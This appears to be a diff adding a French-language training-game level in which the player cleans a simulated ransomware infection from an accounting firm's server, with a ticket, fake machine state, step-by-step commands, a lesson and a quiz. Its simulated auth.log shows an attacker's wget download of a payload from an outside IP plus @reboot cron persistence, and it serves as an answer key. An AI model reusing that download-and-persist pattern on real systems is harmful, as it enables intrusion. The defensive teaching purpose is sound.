@@ -1,0 +1,380 @@
+{
+  "id": "005",
+  "title": "Ransomware au cabinet comptable",
+  "reward": 800,
+  "timeLimitMinutes": 0,
+  "signature": "Mme Alaoui",
+  "ticket": {
+    "from": "n.alaoui@cabinet-alaoui.ma (expert-comptable)",
+    "priority": "CRITIQUE",
+    "subject": "Tous nos fichiers ont un nom bizarre .locked !",
+    "body": [
+      "\"Bonjour, ce matin TOUS les dossiers clients du serveur finissent par .locked et on ne peut plus les ouvrir.",
+      " Un fichier LISEZ-MOI demande 2 bitcoins. Le serveur rame et les fichiers changent encore pendant qu'on parle !",
+      " C'est la période des déclarations fiscales... Faites vite, s'il vous plaît.\""
+    ]
+  },
+  "role": [
+    "TON RÔLE : tu es connecté (root) au serveur de fichiers 'srv-compta' du cabinet.",
+    "TON BUT  : arrêter le chiffrement, supprimer le ransomware et sa relance, et fermer la porte d'entrée du pirate."
+  ],
+  "machine": {
+    "hostname": "srv-compta",
+    "users": [
+      {
+        "name": "root",
+        "password": "Cpt#Root-9921!"
+      },
+      {
+        "name": "alaoui",
+        "password": "Fiscal-Alaoui-77!"
+      },
+      {
+        "name": "stagiaire",
+        "password": "stagiaire2025"
+      }
+    ],
+    "files": [
+      {
+        "name": "/srv/partage/clients_2025.xlsx.locked",
+        "lines": [
+          "(fichier chiffré : illisible sans la clé du pirate)"
+        ]
+      },
+      {
+        "name": "/srv/partage/declarations_TVA.pdf.locked",
+        "lines": [
+          "(fichier chiffré : illisible sans la clé du pirate)"
+        ]
+      },
+      {
+        "name": "/srv/partage/LISEZ-MOI.txt",
+        "lines": [
+          "VOS FICHIERS SONT CHIFFRES !",
+          "Envoyez 2 BTC a l'adresse bc1q-pirate... pour recevoir la cle.",
+          "Vous avez 72 heures. Ne contactez pas la police."
+        ]
+      },
+      {
+        "name": "/usr/local/bin/syncd",
+        "lines": [
+          "ELF (fichier binaire illisible)",
+          "...AES-256 encrypt ... .locked ...",
+          "...LISEZ-MOI.txt ..."
+        ]
+      },
+      {
+        "name": "/backup/partage-dimanche.tgz",
+        "lines": [
+          "(sauvegarde hors ligne de dimanche : intacte !)"
+        ]
+      },
+      {
+        "name": "auth.log",
+        "lines": [
+          "25/Nov 23:02:10 sshd: Failed password for stagiaire from 194.26.29.120",
+          "25/Nov 23:02:14 sshd: Failed password for stagiaire from 194.26.29.120",
+          "25/Nov 23:02:19 sshd: Failed password for stagiaire from 194.26.29.120",
+          "25/Nov 23:02:25 sshd: Accepted password for stagiaire from 194.26.29.120",
+          "25/Nov 23:05:51 sudo: stagiaire : COMMAND=/usr/bin/wget http://194.26.29.120/syncd -O /usr/local/bin/syncd",
+          "25/Nov 23:06:30 sudo: stagiaire : COMMAND=crontab (ajout @reboot /usr/local/bin/syncd)",
+          "26/Nov 08:31:02 sshd: Accepted password for alaoui from 105.155.12.4 (le bureau, normal)"
+        ]
+      }
+    ],
+    "permissions": [
+      {
+        "file": "/usr/local/bin/syncd",
+        "mode": "755",
+        "owner": "root"
+      }
+    ],
+    "processes": [
+      {
+        "pid": 1,
+        "user": "root",
+        "cpu": 0.1,
+        "command": "/sbin/init",
+        "essential": true
+      },
+      {
+        "pid": 318,
+        "user": "root",
+        "cpu": 0.2,
+        "command": "sshd",
+        "essential": true
+      },
+      {
+        "pid": 422,
+        "user": "root",
+        "cpu": 0.0,
+        "command": "cron",
+        "essential": true
+      },
+      {
+        "pid": 610,
+        "user": "root",
+        "cpu": 1.1,
+        "command": "smbd (partage de fichiers)",
+        "essential": true
+      },
+      {
+        "pid": 6666,
+        "user": "root",
+        "cpu": 88.4,
+        "command": "/usr/local/bin/syncd --encrypt /srv/partage",
+        "essential": false,
+        "respawnCron": "syncd",
+        "respawnFile": "/usr/local/bin/syncd"
+      }
+    ],
+    "cron": [
+      "0 1 * * *   /usr/bin/backup.sh /srv/partage",
+      "@reboot     /usr/local/bin/syncd --encrypt /srv/partage",
+      "*/5 * * * * /usr/local/bin/syncd --encrypt /srv/partage"
+    ],
+    "logins": [
+      "alaoui     105.155.12.4      26/Nov 08:31   (bureau)",
+      "stagiaire  194.26.29.120     25/Nov 23:02   (la nuit !)",
+      "alaoui     105.155.12.4      25/Nov 18:10   (bureau)"
+    ]
+  },
+  "objectives": [
+    {
+      "id": "proc",
+      "label": "chiffrement arrêté",
+      "type": "processKilled",
+      "process": "syncd"
+    },
+    {
+      "id": "cron",
+      "label": "relance supprimée",
+      "type": "cronRemoved",
+      "contains": "syncd"
+    },
+    {
+      "id": "file",
+      "label": "ransomware supprimé",
+      "type": "fileDeleted",
+      "file": "/usr/local/bin/syncd"
+    },
+    {
+      "id": "pwd",
+      "label": "mot de passe 'stagiaire' changé",
+      "type": "passwordChanged",
+      "user": "stagiaire"
+    },
+    {
+      "id": "ip",
+      "label": "IP du pirate bloquée",
+      "type": "ipBlocked",
+      "ip": "194.26.29.120"
+    }
+  ],
+  "warnings": [
+    {
+      "when": "processKilled",
+      "value": "smbd",
+      "message": [
+        "ATTENTION : smbd, c'est le PARTAGE DE FICHIERS du cabinet. Sans lui, personne ne travaille."
+      ]
+    },
+    {
+      "when": "fileDeleted",
+      "value": "/backup/partage-dimanche.tgz",
+      "message": [
+        "CATASTROPHE : c'était la sauvegarde qui permettait de tout récupérer SANS payer !",
+        "Ne supprime jamais une sauvegarde pendant une attaque."
+      ]
+    },
+    {
+      "when": "ipBlocked",
+      "value": "105.155.12.4",
+      "message": [
+        "Attention : 105.155.12.4 est le BUREAU du cabinet (connexion normale). Débloque-le :  ufw allow 105.155.12.4"
+      ]
+    }
+  ],
+  "steps": [
+    {
+      "title": "Trouver le programme",
+      "instruction": "Regarde ce qui tourne :  top",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "ps"
+      },
+      "explanation": [
+        "[OK] /usr/local/bin/syncd utilise 88 % du processeur avec '--encrypt /srv/partage' : c'est le RANSOMWARE,",
+        "     il est en train de chiffrer les fichiers. Chaque seconde compte !"
+      ],
+      "hints": [
+        "Un programme est en train de travailler très fort.",
+        "La commande qui liste les programmes par CPU a 3 lettres.",
+        "Tape exactement :  top"
+      ]
+    },
+    {
+      "title": "Arrêter le chiffrement",
+      "instruction": "Arrête-le tout de suite :  kill 6666",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "proc"
+      },
+      "explanation": [
+        "[OK] Le chiffrement est arrêté. Les fichiers déjà chiffrés restent .locked, mais plus aucun autre ne sera touché."
+      ],
+      "hints": [
+        "Le numéro (PID) de syncd est affiché dans top.",
+        "kill + le PID arrête un programme.",
+        "Tape exactement :  kill 6666"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Chercher les relances",
+      "instruction": "Regarde les tâches planifiées :  crontab -l",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "crontab"
+      },
+      "explanation": [
+        "[OK] DEUX tâches relancent syncd : au démarrage (@reboot) et toutes les 5 minutes (*/5).",
+        "     La tâche n°1 (backup.sh) est la sauvegarde normale : on la garde."
+      ],
+      "hints": [
+        "Un ransomware veut revenir après un kill.",
+        "Les tâches automatiques se voient avec crontab.",
+        "Tape exactement :  crontab -l"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Supprimer les relances",
+      "instruction": "Supprime les tâches pirates :  crontab -d 3  puis  crontab -d 2",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "cron"
+      },
+      "explanation": [
+        "[OK] Plus aucune relance de syncd. (Supprime bien les DEUX lignes qui contiennent syncd.)"
+      ],
+      "hints": [
+        "Les lignes 2 et 3 lancent syncd.",
+        "Commence par la 3 (sinon les numéros changent).",
+        "Tape :  crontab -d 3  puis  crontab -d 2"
+      ]
+    },
+    {
+      "title": "Supprimer le ransomware",
+      "instruction": "Supprime le programme :  rm /usr/local/bin/syncd",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "file"
+      },
+      "explanation": [
+        "[OK] Le ransomware est supprimé du serveur."
+      ],
+      "hints": [
+        "Le programme est un fichier dans /usr/local/bin.",
+        "rm supprime un fichier.",
+        "Tape exactement :  rm /usr/local/bin/syncd"
+      ]
+    },
+    {
+      "title": "Comprendre l'entrée",
+      "instruction": "Regarde comment il est entré :  grep stagiaire auth.log",
+      "doneWhen": {
+        "type": "grepFound",
+        "file": "auth.log",
+        "mustContain": [
+          "Accepted",
+          "stagiaire"
+        ]
+      },
+      "explanation": [
+        "[OK] Le pirate a deviné le mot de passe du compte 'stagiaire' (en 4 essais !), puis a téléchargé syncd.",
+        "     Le mot de passe 'stagiaire2025' était beaucoup trop simple."
+      ],
+      "hints": [
+        "Le journal auth.log garde les connexions.",
+        "Cherche le compte qui s'est connecté la nuit.",
+        "Tape exactement :  grep stagiaire auth.log"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Changer le mot de passe",
+      "instruction": "Change le mot de passe faible :  passwd stagiaire",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "pwd"
+      },
+      "explanation": [
+        "[OK] Le compte stagiaire a maintenant un mot de passe fort."
+      ],
+      "hints": [
+        "Le pirate connaît le mot de passe de 'stagiaire'.",
+        "La commande passwd change un mot de passe.",
+        "Tape :  passwd stagiaire  (puis 3 mots + chiffre + symbole)"
+      ]
+    },
+    {
+      "title": "Bloquer le pirate",
+      "instruction": "Bloque son adresse :  ufw deny 194.26.29.120",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "ip"
+      },
+      "explanation": [
+        "[OK] Le pirate ne peut plus revenir. Les fichiers .locked seront restaurés depuis la sauvegarde de dimanche."
+      ],
+      "hints": [
+        "L'IP du pirate est dans auth.log.",
+        "C'est celle des connexions de la nuit : 194.26.29.120.",
+        "Tape exactement :  ufw deny 194.26.29.120"
+      ]
+    }
+  ],
+  "lesson": [
+    "FICHE DE COURS : RANSOMWARE (RANÇONGICIEL)",
+    "",
+    "1. Un ransomware CHIFFRE les fichiers (.locked) et demande une rançon pour la clé.",
+    "2. URGENCE : arrêter le programme (kill) pour sauver les fichiers pas encore touchés.",
+    "3. Supprimer la PERSISTANCE (cron @reboot, */5) et le fichier du ransomware.",
+    "4. NE PAS PAYER : rien ne garantit la clé, et ça finance les pirates.",
+    "5. On récupère grâce à une SAUVEGARDE HORS LIGNE (règle 3-2-1). Sans elle, tout est perdu.",
+    "6. L'entrée : un mot de passe faible sur SSH. Mots de passe forts + 2FA + bloquer les essais répétés."
+  ],
+  "quiz": [
+    {
+      "question": "Que faire EN PREMIER quand un ransomware chiffre encore des fichiers ?",
+      "choices": [
+        "arrêter le programme (kill)",
+        "payer la rançon",
+        "redémarrer le serveur"
+      ],
+      "answer": 0,
+      "explanation": "Chaque seconde, d'autres fichiers sont chiffrés. Redémarrer le relancerait (@reboot) !"
+    },
+    {
+      "question": "Comment récupérer les fichiers .locked sans payer ?",
+      "choices": [
+        "avec une sauvegarde hors ligne",
+        "en renommant les fichiers",
+        "avec un antivirus"
+      ],
+      "answer": 0,
+      "explanation": "Renommer ne déchiffre rien : seule une bonne sauvegarde permet de tout retrouver."
+    },
+    {
+      "question": "Par où le pirate est-il entré ?",
+      "choices": [
+        "mot de passe faible du compte stagiaire",
+        "une clé USB",
+        "le Wi-Fi des clients"
+      ],
+      "answer": 0,
+      "explanation": "4 essais ont suffi : 'stagiaire2025' était bien trop simple."
+    }
+  ]
+}
